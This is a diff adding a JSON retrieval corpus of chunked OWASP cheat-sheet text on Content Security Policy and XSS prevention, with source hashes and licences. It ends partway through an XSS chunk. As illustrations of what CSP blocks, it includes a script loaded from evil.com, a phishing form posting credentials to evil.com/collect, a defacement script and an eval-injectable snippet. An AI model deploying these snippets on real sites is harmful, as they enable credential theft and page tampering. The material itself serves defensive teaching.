@@ -1,0 +1,854 @@
+{
+  "sources": [
+    {
+      "sourceId": "csp",
+      "title": "Content Security Policy",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "hash": "4d5e2f4d1c42ae58672fabb8088b2254ce5e6990432b58e110604942f14b34d0",
+      "license": "CC-BY-SA-4.0",
+      "url": "https://github.com/OWASP/CheatSheetSeries/blob/f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89/cheatsheets/Content_Security_Policy_Cheat_Sheet.md"
+    },
+    {
+      "sourceId": "xss",
+      "title": "Cross Site Scripting Prevention",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "hash": "e4bbeced6010bb9029061910e97f01f4391cb8b89d1a0f31a390ca5a00a5e9a8",
+      "license": "CC-BY-SA-4.0",
+      "url": "https://github.com/OWASP/CheatSheetSeries/blob/f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.md"
+    },
+    {
+      "sourceId": "html5",
+      "title": "HTML5 Security",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "hash": "e60bd4a55f5233938ffcbb3fdf429f13cdc663b8e659a77aeb633bc1e37d2c96",
+      "license": "CC-BY-SA-4.0",
+      "url": "https://github.com/OWASP/CheatSheetSeries/blob/f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89/cheatsheets/HTML5_Security_Cheat_Sheet.md"
+    },
+    {
+      "sourceId": "third-party-js",
+      "title": "Third Party Javascript Management",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "hash": "2fe93a65dc1fb97535ecefb22e927ed9c5b84fcfca1b4336e8965c49a01e3715",
+      "license": "CC-BY-SA-4.0",
+      "url": "https://github.com/OWASP/CheatSheetSeries/blob/f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89/cheatsheets/Third_Party_Javascript_Management_Cheat_Sheet.md"
+    }
+  ],
+  "chunks": [
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Introduction",
+      "chunkId": "csp-001",
+      "text": "This article brings forth a way to integrate the __defense in depth__ concept to the client-side of web applications. By injecting the Content-Security-Policy (CSP) headers from the server, the browser is aware and capable of protecting the user from dynamic calls that will load content into the page currently being visited.",
+      "hash": "93f74f680edd3ab5226e1a3e385921654af4c518e770b3218fb89317ebb92dea"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Context",
+      "chunkId": "csp-002",
+      "text": "The increase in XSS (Cross-Site Scripting), clickjacking, and cross-site leak vulnerabilities demands a more __defense in depth__ security approach.",
+      "hash": "e9dc09b5b60118012e1107924e4890fdfd3ce7c2672fe5950440ca1521d6f82a"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Defense against XSS",
+      "chunkId": "csp-003",
+      "text": "CSP defends against XSS attacks in the following ways:",
+      "hash": "03daba788696f6f7ed929240a6382675db7f458571b25ad9eed5e6fdf646a24a"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "1. Restricting Inline Scripts",
+      "chunkId": "csp-004",
+      "text": "By preventing the page from executing inline scripts, attacks like injecting\n\n```html\n<script>document.body.innerHTML='defaced'</script>\n```\n\n will not work.",
+      "hash": "0818e44fad6bd7bdc8a65f3310103c6132693a9bf13648b5649c4a4752a292d1"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "2. Restricting Remote Scripts",
+      "chunkId": "csp-005",
+      "text": "By preventing the page from loading scripts from arbitrary servers, attacks like injecting\n\n```html\n<script src=\"https://evil.com/hacked.js\"></script>\n```\n\nwill not work.",
+      "hash": "be6a91a51fa611266b4588fcfbdff3a85ab3ce185dd974180062816644a389b2"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "3. Restricting Unsafe JavaScript",
+      "chunkId": "csp-006",
+      "text": "By preventing the page from executing text-to-JavaScript functions like `eval`, the website will be safe from vulnerabilities like the this:\n\n```js\n// A Simple Calculator\nvar op1 = getUrlParameter(\"op1\");\nvar op2 = getUrlParameter(\"op2\");\nvar sum = eval(`${op1} + ${op2}`);\nconsole.log(`The sum is: ${sum}`);\n```",
+      "hash": "7097d4355e893d80b1c59b690c4e3eb6809a159779c97308e1cb725b118a926e"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "4. Restricting Form submissions",
+      "chunkId": "csp-007",
+      "text": "By restricting where HTML forms on your website can submit their data, injecting phishing forms won't work either.\n\n```html\n<form method=\"POST\" action=\"https://evil.com/collect\">\n<h3>Session expired! Please login again.</h3>\n<label>Username</label>\n<input type=\"text\" name=\"username\"/>\n\n<label>Password</label>\n<input type=\"password\" name=\"pass\"/>\n\n<input type=\"Submit\" value=\"Login\"/>\n</form>\n```",
+      "hash": "28d63db7298d3264ce4d336a2b47b15c51103b905f5b3509f3f1f6c1b7a53d20"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "5. Restricting Objects",
+      "chunkId": "csp-008",
+      "text": "And by restricting the HTML [object](https://developer.mozilla.org/en-US/docs/Web/HTML/Element/object) tag, it also won't be possible for an attacker to inject malicious flash/Java/other legacy executables on the page.",
+      "hash": "01574cc8bfdcae6c8d20ce7f791313fe5107986e176d55cfcd17169bb24b71ce"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Defense against framing attacks",
+      "chunkId": "csp-009",
+      "text": "Attacks like clickjacking and some variants of browser side-channel attacks (xs-leaks) require a malicious website to load the target website in a frame.\n\nHistorically the `X-Frame-Options` header has been used for this, but it has been obsoleted by the `frame-ancestors` CSP directive.",
+      "hash": "87501a74120cbdc3e6ff5d17178b2fbbf8673b896a5c190759e27c269c40ee2b"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Defense in Depth",
+      "chunkId": "csp-010",
+      "text": "A strong CSP provides an effective __second layer__ of protection against various types of vulnerabilities, especially XSS. Although CSP doesn't prevent web applications from *containing* vulnerabilities, it can make those vulnerabilities significantly more difficult for an attacker to exploit.\n\nEven on a fully static website, which does not accept any user input, a CSP can be used to enforce the use of [Subresource Integrity (SRI)](https://developer.mozilla.org/en-US/docs/Web/Security/Subresource_Integrity). This can help prevent malicious code from being loaded on the website if one of the third-party sites hosting JavaScript files (such as analytics scripts) is compromised.\n\nWith all that being said, CSP __should not__ be relied upon as the only defensive mechanism against XSS. You must still follow good development practices such as the ones described in [Cross-Site Scripting Prevention Cheat Sheet](Cross_Site_Scripting_Prevention_Cheat_Sheet.md), and then deploy CSP on top of that as a bonus security layer.",
+      "hash": "6aad1d18fa296e566c15d738a797e589a77eaad3da71d44257228b44382f74cf"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Policy Delivery",
+      "chunkId": "csp-011",
+      "text": "You can deliver a Content Security Policy to your website in three ways.",
+      "hash": "cea200a79ebb8a7b44e19f5688f794150653e2c3a919e74552061277fdbf9df6"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "1. Content-Security-Policy Header",
+      "chunkId": "csp-012",
+      "text": "Send a Content-Security-Policy HTTP response header from your web server.\n\n```text\nContent-Security-Policy: ...\n```\n\nUsing a header is the preferred way and supports the full CSP feature set. Send it in all HTTP responses, not just the index page.\n\nThis is a W3C Spec standard header. Supported by Firefox 23+, Chrome 25+ and Opera 19+",
+      "hash": "664e512a9a53147fa7d0bc72555c065bc5bc2f166fc1b36cd9252c4bf804754c"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "2. Content-Security-Policy-Report-Only Header",
+      "chunkId": "csp-013",
+      "text": "Using the `Content-Security-Policy-Report-Only`, you can deliver a CSP that doesn't get enforced.\n\n```text\nContent-Security-Policy-Report-Only: ...\n```\n\nStill, violation reports are printed to the console and delivered to a violation endpoint if the `report-to` and `report-uri` directives are used.\n\nThis is also a W3C Spec standard header. Supported by Firefox 23+, Chrome 25+ and Opera 19+, whereby the policy is non-blocking (\"fail open\") and a report is sent to the URL designated by the `report-uri` (or newer `report-to`) directive. This is often used as a precursor to utilizing CSP in blocking mode (\"fail closed\")\n\nBrowsers fully support the ability of a site to use both `Content-Security-Policy` and `Content-Security-Policy-Report-Only` together, without any issues. This pattern can be used for example to run a strict `Report-Only` policy (to get many violation reports), while having a looser enforced policy (to avoid breaking legitimate site functionality).",
+      "hash": "f37caff6f005276ff1183906f7707071cd52b4893e834058b31cc81c6b7063df"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "3. Content-Security-Policy Meta Tag",
+      "chunkId": "csp-014",
+      "text": "Sometimes you cannot use the Content-Security-Policy header if you are, e.g., Deploying your HTML files in a CDN where the headers are out of your control.\n\nIn this case, you can still use CSP by specifying a `http-equiv` meta tag in the HTML markup, like so:\n\n```html\n<meta http-equiv=\"Content-Security-Policy\" content=\"...\">\n```\n\nAlmost everything is still supported, including full XSS defenses. However, you will not be able to use [framing protections](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Content-Security-Policy/frame-ancestors), [sandboxing](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Content-Security-Policy/sandbox), or a [CSP violation logging endpoint](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Content-Security-Policy/report-to).",
+      "hash": "a94657537929c59738db71a2a3ff001a1c539666588495b3a5bbaf2931d2b2cb"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "WARNING",
+      "chunkId": "csp-015",
+      "text": "__DO NOT__ use `X-Content-Security-Policy` or `X-WebKit-CSP`. Their implementations are obsolete (since Firefox 23, Chrome 25), limited, inconsistent, and incredibly buggy.",
+      "hash": "996efc2a046270a48993151fcb05df1b5abaacc90f71bbc4d4be7188175bac09"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "CSP Types (granular/allowlist based or strict)",
+      "chunkId": "csp-016",
+      "text": "For original research on allowlist weaknesses, see [CSP Is Dead, Long Live CSP!](https://research.google/pubs/csp-is-dead-long-live-csp-on-the-insecurity-of-whitelists-and-the-future-of-content-security-policy/).\n\nThe original mechanism for building a CSP involved creating allow-lists which would define the content and sources that were permitted in the context of the HTML page.\n\nHowever, current leading practice is to create a \"Strict\" CSP which is much easier to deploy and more secure as it is less likely to be bypassed.",
+      "hash": "21080d1cf90c3e3a14837c556947efdde7c2938b66c7a1663e0a5c4553ed3b67"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Strict CSP",
+      "chunkId": "csp-017",
+      "text": "A strict CSP can be created by using a limited number of the granular [Fetch Directives listed below](#fetch-directives) along with one of two mechanisms:\n\n- Nonce based\n- Hash based\n\nThe `strict-dynamic` directive can optionally also be used to make it easier to implement a Strict CSP.\n\nThe following sections will provide some basic guidance to these mechanisms but it is strongly recommended to follow Google's detailed and methodological instructions for creating a Strict CSP:\n\n__[Mitigate cross-site scripting (XSS) with a strict Content Security Policy (CSP)](https://web.dev/strict-csp/)__",
+      "hash": "e9a06a0d58bfb95b402fef416b615690f5e23903bf2ac120335664d3c7473150"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Nonce based",
+      "chunkId": "csp-018",
+      "text": "Nonces are unique one-time-use random values that you generate for each HTTP response, and add to the Content-Security-Policy header, like so:\n\n```js\nconst nonce = uuid.v4();\nscriptSrc += ` 'nonce-${nonce}'`;\n```\n\nYou would then pass this nonce to your view (using nonces requires a non-static HTML) and render script tags that look something like this:\n\n```html\n<script nonce=\"<%= nonce %>\">\n    ...\n</script>\n```",
+      "hash": "aa590bb2d3319bbe1eb398243f7469dfb8dcf1825b6217bb93e6f4e41100d679"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Warning",
+      "chunkId": "csp-019",
+      "text": "__Don't__ create a middleware that replaces all script tags with \"script nonce=...\" because attacker-injected scripts will then get the nonces as well. You need an actual HTML templating engine to use nonces.",
+      "hash": "7316270d2744b01b86fa3ba1afcee1a16f10dcdc0ae757c5847024dc2d0566e8"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Hashes",
+      "chunkId": "csp-020",
+      "text": "When inline scripts are required, the `script-src 'hash_algo-hash'` is another option for allowing only specific scripts to execute.\n\n```text\nContent-Security-Policy: script-src 'sha256-V2kaaafImTjn8RQTWZmF4IfGfQ7Qsqsw9GWaFjzFNPg='\n```\n\nTo get the hash, look at Google Chrome developer tools for violations like this:\n\n> ❌ Refused to execute inline script because it violates the following Content Security Policy directive: \"...\" Either the 'unsafe-inline' keyword, a hash (__'sha256-V2kaaafImTjn8RQTWZmF4IfGfQ7Qsqsw9GWaFjzFNPg='__), or a nonce...\n\nYou can also use this [hash generator](https://report-uri.com/home/hash). This is a great [example](https://csp.withgoogle.com/docs/faq.html#static-content) of using hashes.",
+      "hash": "eac9cfddaf50fe8d4fef2eaa7f15cc00f18c4fb7d8c7391ea1529f57d793cc5b"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Note",
+      "chunkId": "csp-021",
+      "text": "Using hashes can be a risky approach. If you change *anything* inside the script tag (even whitespace) by, e.g., formatting your code, the hash will be different, and the script won't render.",
+      "hash": "44bc1fa841b39863e865059978e97e41f1577647ff30dae427d074deb629348e"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "strict-dynamic",
+      "chunkId": "csp-022",
+      "text": "The `strict-dynamic` directive can be used as part of a Strict CSP in combination with either hashes or nonces.\n\nIf a script block which has either the correct hash or nonce is creating additional DOM elements and executing JS inside of them, `strict-dynamic` tells the browser to trust those elements as well without having to explicitly add nonces or hashes for each one.\n\nNote that while `strict-dynamic` is a CSP level 3 feature, CSP level 3 is very widely supported in common, modern browsers.\n\nFor more details, check out [strict-dynamic usage](https://w3c.github.io/webappsec-csp/#strict-dynamic-usage).",
+      "hash": "ecbfcc98a3ec48abb711c5df8df62136437166a2182f7b0f809403097f113d1d"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Detailed CSP Directives",
+      "chunkId": "csp-023",
+      "text": "Multiple types of directives exist that allow the developer to control the flow of the policies granularly. Note that creating a non-Strict policy that is too granular or permissive is likely to lead to bypasses and a loss of protection.",
+      "hash": "2d2674e5a94155651ceb0b0795540e04d976c29ffade5e05b1cf024fa6541a5f"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Fetch Directives",
+      "chunkId": "csp-024",
+      "text": "Fetch directives tell the browser the locations to trust and load resources from.\n\nMost fetch directives have a certain [fallback list specified in w3](https://www.w3.org/TR/CSP3/#directive-fallback-list). This list allows for granular control of the source of scripts, images, files, etc.\n\n- `child-src` allows the developer to control nested browsing contexts and worker execution contexts.\n- `connect-src` provides control over fetch requests, XHR, eventsource, beacon and websockets connections.\n- `font-src` specifies which URLs to load fonts from.\n- `img-src` specifies the URLs that images can be loaded from.\n- `manifest-src` specifies the URLs that application manifests may be loaded from.\n- `media-src` specifies the URLs from which video, audio and text track resources can be loaded from.\n- `prefetch-src` was an experimental directive for prefetch/prerender resource URLs. It was __removed from the CSP Level 3 specification__ and is ignored by modern browsers — do not rely on it for defense. Constrain scripts, styles, and default fetches with the standard fetch directives instead.\n- `object-src` specifies the URLs from which plugins can be loaded from.\n- `script-src` specifies the locations from which a script can be executed from. It is a fallback directive for other script-like directives.\n    - `script-src-elem` controls the location from which execution of script requests and blocks can occur.\n    - `script-src-attr` controls the execution of event handlers.\n- `style-src` controls from where styles get applied to a document. This includes `<link>` elements, `@import` rules, and requests originating from a `Link` HTTP response header field.\n    - `style-src-elem` controls styles except for inline attributes.\n    - `style-src-attr` controls styles attributes.\n- `default-src` is a fallback directive for the other fetch directives. Directives that are specified have no inheritance, yet directives that are not specified will fall back to the value of `default-src`.",
+      "hash": "d0ea64839be3d9dfcbbb2cde8c739774fd932a3a92600faa1bd3ad294dc549fd"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Document Directives",
+      "chunkId": "csp-025",
+      "text": "Document directives instruct the browser about the properties of the document to which the policies will apply to.\n\n- `base-uri` specifies the possible URLs that the `<base>` element can use.\n- `plugin-types` has been [removed from the CSP specification](https://bugs.webkit.org/show_bug.cgi?id=220724). Do not rely on it to enforce content types. Use `object-src 'none'` when embedded objects are unnecessary, as in the [strict policy examples](#strict-policy).\n- `sandbox` restricts a page's actions such as submitting forms.\n    - Only applies when used with the request header `Content-Security-Policy`.\n    - Not specifying a value for the directive activates all of the sandbox restrictions. `Content-Security-Policy: sandbox;`\n    - [Sandbox syntax](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Content-Security-Policy/sandbox#Syntax)",
+      "hash": "368d335521aa05516a92f274f0aa1eadf23f496bd1c1598ef074ac8d874cc384"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Navigation Directives",
+      "chunkId": "csp-026",
+      "text": "Navigation directives instruct the browser about the locations that the document can navigate to or be embedded from.\n\n- `form-action` restricts the URLs which the forms can submit to.\n- `frame-ancestors` restricts the URLs that can embed the requested resource inside of  `<frame>`, `<iframe>`, `<object>`, `<embed>`, or `<applet>` elements.\n    - If this directive is specified in a `<meta>` tag, the directive is ignored.\n    - This directive doesn't fallback to the `default-src` directive.\n    - `X-Frame-Options` is rendered obsolete by this directive and is ignored by the user agents.",
+      "hash": "b658f62095fca0f6a66bf70eb1cc239bffb32872e89ffd9de7eea0f5475dd8b6"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Reporting Directives",
+      "chunkId": "csp-027",
+      "text": "Reporting directives deliver violations of prevented behaviors to specified locations. These directives serve no purpose on their own and are dependent on other directives.\n\n- `report-to` (CSP Level 3, used together with the [Reporting API](https://developer.mozilla.org/en-US/docs/Web/API/Reporting_API)) is the __primary, current__ reporting directive. It references an endpoint name defined in the [Reporting-Endpoints response header](https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Reporting-Endpoints#syntax), which uses comma-separated `name=\"URL\"` entries. The legacy `Report-To` header uses JSON instead.\n    - [MDN report-to documentation](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Content-Security-Policy/report-to)\n- `report-uri` is __deprecated__ by CSP Level 3 in favor of `report-to`. It takes a URI that reports are sent to.\n    - Format: `Content-Security-Policy: report-uri https://example.com/csp-reports`\n\nFor backward compatibility, declare both directives in conjunction. Browsers that support `report-to` will use it and ignore `report-uri`; older browsers fall back to `report-uri`. Once support for legacy browsers is no longer required, `report-uri` can be removed.",
+      "hash": "d2cbbbe0c4ebfc2aa1b091f25d64721dc4b6f9ed4f221b2b3731b0e17d021982"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Special Directive Sources",
+      "chunkId": "csp-028",
+      "text": "| Value            | Description                                                                 |\n|------------------|-----------------------------------------------------------------------------|\n| 'none'           | No URLs match.                                                              |\n| 'self'           | Refers to the origin site with the same scheme and port number.             |\n| 'unsafe-inline'  | Allows the usage of inline scripts or styles.                               |\n| 'unsafe-eval'    | Allows the usage of eval in scripts.                                        |\n\nTo better understand how the directive sources work, check out the [source lists from w3c](https://w3c.github.io/webappsec-csp/#framework-directive-source-list).",
+      "hash": "ee7b74d2d08157ec013258677e6e0a71379aabb57909bc7bfdddbf882c541acd"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Strict Policy",
+      "chunkId": "csp-029",
+      "text": "A strict policy's role is to protect against classical stored, reflected, and some of the DOM XSS attacks and should be the optimal goal of any team trying to implement CSP.\n\nAs noted above, Google went ahead and set up a detailed and methodological [instructions](https://web.dev/strict-csp) for creating a Strict CSP.\n\nBased on those instructions, one of the following two policies can be used to apply a strict policy:",
+      "hash": "d9532c3c93db75ce13a3298faca2d00b0d445dbbd8804ad47596cd092841e2c5"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Nonce-based Strict Policy",
+      "chunkId": "csp-030",
+      "text": "```text\nContent-Security-Policy:\n  script-src 'nonce-{RANDOM}' 'strict-dynamic';\n  object-src 'none';\n  base-uri 'none';\n```",
+      "hash": "54471c2ea256da243619928990c8f257706dc9af3be7b0e8a2cffc1902b35d87"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Hash-based Strict Policy",
+      "chunkId": "csp-031",
+      "text": "```text\nContent-Security-Policy:\n  script-src 'sha256-{HASHED_INLINE_SCRIPT}' 'strict-dynamic';\n  object-src 'none';\n  base-uri 'none';\n```",
+      "hash": "6ccd43bdb415fde7f7c2de8aef3403b05994c581ee9484b9478f87f2b734b3d6"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Basic non-Strict CSP Policy",
+      "chunkId": "csp-032",
+      "text": "This policy can be used if it is not possible to create a Strict Policy and it prevents cross-site framing and cross-site form-submissions. It will only allow resources from the originating domain for all the default level directives and will not allow inline scripts/styles to execute.\n\nIf your application functions with these restrictions, it drastically reduces your attack surface and works with most modern browsers.\n\nThe most basic policy assumes:\n\n- All resources are hosted by the same domain of the document.\n- There are no inlines or evals for scripts and style resources.\n- There is no need for other websites to frame the website.\n- There are no form-submissions to external websites.\n\n```text\nContent-Security-Policy: default-src 'self'; frame-ancestors 'self'; form-action 'self';\n```\n\nTo tighten further, one can apply the following:\n\n```text\nContent-Security-Policy: default-src 'none'; script-src 'self'; connect-src 'self'; img-src 'self'; style-src 'self'; frame-ancestors 'self'; form-action 'self';\n```\n\nThis policy allows images, scripts, AJAX, and CSS from the same origin and does not allow any other resources to load (e.g., object, frame, media, etc.).",
+      "hash": "fc95afa46207e7cc44ad78c63604ab9fcbcbf96acd3650c62421a42fc56f164c"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Upgrading insecure requests",
+      "chunkId": "csp-033",
+      "text": "If the developer is migrating from HTTP to HTTPS, the following directive will ensure that all requests will be sent over HTTPS with no fallback to HTTP:\n\n```text\nContent-Security-Policy: upgrade-insecure-requests;\n```",
+      "hash": "c3fc1eba16d1d082111839890f4d0ba8ef4d445b10bd5fe6cd4457bb82bc0360"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Preventing framing attacks (clickjacking, cross-site leaks)",
+      "chunkId": "csp-034",
+      "text": "- To prevent all framing of your content use:\n    - `Content-Security-Policy: frame-ancestors 'none';`\n- To allow for the site itself, use:\n    - `Content-Security-Policy: frame-ancestors 'self';`\n- To allow for trusted domain, do the following:\n    - `Content-Security-Policy: frame-ancestors trusted.com;`",
+      "hash": "425f3f833d2b24a51c8d6c5bb814870fde1bae38630f22c12f51a59a29f4aaa4"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Refactoring inline code",
+      "chunkId": "csp-035",
+      "text": "When `default-src` or `script-src*` directives are active, CSP by default disables any JavaScript code placed inline in the HTML source, such as this:\n\n```javascript\n<script>\nvar foo = \"314\"\n<script>\n```\n\nThe inline code can be moved to a separate JavaScript file and the code in the page becomes:\n\n```javascript\n<script src=\"app.js\">\n</script>\n```\n\nWith `app.js` containing the `var foo = \"314\"` code.\n\nThe inline code restriction also applies to `inline event handlers`, so that the following construct will be blocked under CSP:\n\n```html\n<button id=\"button1\" onclick=\"doSomething()\">\n```\n\nThis should be replaced by `addEventListener` calls:\n\n```javascript\ndocument.getElementById(\"button1\").addEventListener('click', doSomething);\n```",
+      "hash": "f6a357d140fb6b8ce8c90185018e29c283a510043baba9ee76532e878107ccd3"
+    },
+    {
+      "sourceId": "csp",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "References",
+      "chunkId": "csp-036",
+      "text": "- [W3C Content Security Policy Level 3](https://www.w3.org/TR/CSP3/)\n- [MDN Content-Security-Policy header](https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Content-Security-Policy)\n- [Strict CSP deployment guidance](https://web.dev/articles/strict-csp)",
+      "hash": "c4e9d534544120c263c291cbd14eacf102fe0a1fc30fc1ed593a67f3babcb860"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Introduction",
+      "chunkId": "xss-001",
+      "text": "This cheat sheet helps developers prevent XSS vulnerabilities.\n\nCross-Site Scripting (XSS) is a misnomer. Originally this term was derived from early versions of the attack that were primarily focused on stealing data cross-site. Since then, the term has widened to include injection of basically any content. XSS attacks are serious and can lead to account impersonation, observing user behavior, loading external content, stealing sensitive data, and more.\n\n**This cheatsheet contains techniques to prevent or limit the impact of XSS. Since no single technique will solve XSS, using the right combination of defensive techniques will be necessary to prevent XSS.**",
+      "hash": "445699eb8fdbc8d8ecceee3cd6c8f11849f327390ebf6b88c4f2a11d5a70bb1c"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Framework Security",
+      "chunkId": "xss-002",
+      "text": "Fortunately, applications built with modern web frameworks have fewer XSS bugs, because these frameworks steer developers towards good security practices and help mitigate XSS by using templating, auto-escaping, and more. However, developers need to know that problems can occur if frameworks are used insecurely, such as:\n\n- _escape hatches_ that frameworks use to directly manipulate the DOM\n- React’s `dangerouslySetInnerHTML` without sanitizing the HTML\n- Unvalidated URL values: [React 19 blocks `javascript:` URLs in `src` and `href`](https://react.dev/blog/2024/04/25/react-19-upgrade-guide#other-breaking-changes), but this does not replace application-specific [URL validation](#xss-prevention-rules-summary)\n- Angular’s `bypassSecurityTrustAs*` functions\n- Lit's `unsafeHTML` function\n- Polymer's `inner-h-t-m-l` attribute and `htmlLiteral` function\n- Template injection\n- Out of date framework plugins or components\n- and more\n\nWhen you use a modern web framework, you need to know how your framework prevents XSS and where it has gaps. There will be times where you need to do something outside the protection provided by your framework, which means that Output Encoding and HTML Sanitization can be critical. OWASP will be producing framework specific cheatsheets for React, Vue, and Angular.",
+      "hash": "27973c15df00db27abe612b63544d5f8cc46bd4404d532f6f836dedcd6369462"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "XSS Defense Philosophy",
+      "chunkId": "xss-003",
+      "text": "XSS happens when an application puts untrusted data into a page in a way that lets the browser treat it as code. For example, a user's comment that should appear as plain text instead runs as JavaScript or adds HTML the attacker controls. Untrusted data is anything your application did not create itself, such as form input, URL parameters, data stored by users, and responses from other services.\n\nTo prevent XSS, every place where untrusted data is added to the page needs protection. Coverage is what matters: an application that protects 99 places and misses one is still vulnerable. Many frameworks escape every value they render by default, whether it is trusted or not. We recommend this approach, because it does not depend on deciding correctly which data is untrusted.\n\nThe appropriate protection depends on how the data is used. Prefer safe APIs that treat data as text. When inserting data into a context that interprets syntax, use the appropriate context-specific output encoding. When an application needs to accept user-authored HTML, use a maintained HTML sanitizer. Input validation can enforce expected formats, but it does not replace these protections. Framework security features help prevent XSS, but unsafe APIs and framework bypasses can reintroduce vulnerabilities.",
+      "hash": "e2b92db83b07c64122029e690d4ded792fc7a9c55a9c1b1db7b9df910df6315a"
+    },
+    {
+      "sourceId": "xss",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Output Encoding",
+      "chunkId": "xss-004",
